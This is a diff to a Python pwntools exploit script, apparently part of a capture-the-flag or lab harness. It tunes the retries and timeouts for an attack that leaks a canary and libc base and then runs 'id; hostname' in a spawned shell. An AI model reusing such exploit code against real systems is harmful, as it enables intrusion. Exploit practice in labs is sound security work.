@@ -98,7 +98,7 @@ def attempt(libc):
     # 4) 対話シェル
     os.write(m, b"id; hostname; echo PWNED_READ_NOFMT\n")
     time.sleep(0.4)
-    out = read_for(m, 0.6)
+    out = read_for(m, 2.0)
     p.kill(); os.close(m); os.close(s)
 
     if b"PWNED_READ_NOFMT" in out or b"uid=" in out:
@@ -109,7 +109,8 @@ def attempt(libc):
 def main():
     elf = ELF(binary(BIN), checksec=False)
     libc = libc_elf()
-    for i in range(20):
+    # 並列実行の負荷で 20 回とも外れたことがあるので、待ち時間と回数に余裕を持たせる
+    for i in range(40):
         res, err = attempt(libc)
         if res:
             base, canary, out = res
@@ -119,7 +120,9 @@ def main():
                         i, out.decode(errors="replace").strip())
             return
         log.info("try %d: %s", i, err)
-    log.error("失敗しました")
+    # pwntools の log.error は例外を投げる（トレースバックで落ちる）ので failure を使う
+    log.failure("40 回試してシェルに届かなかった")
+    return False
 
 
 def run() -> bool:
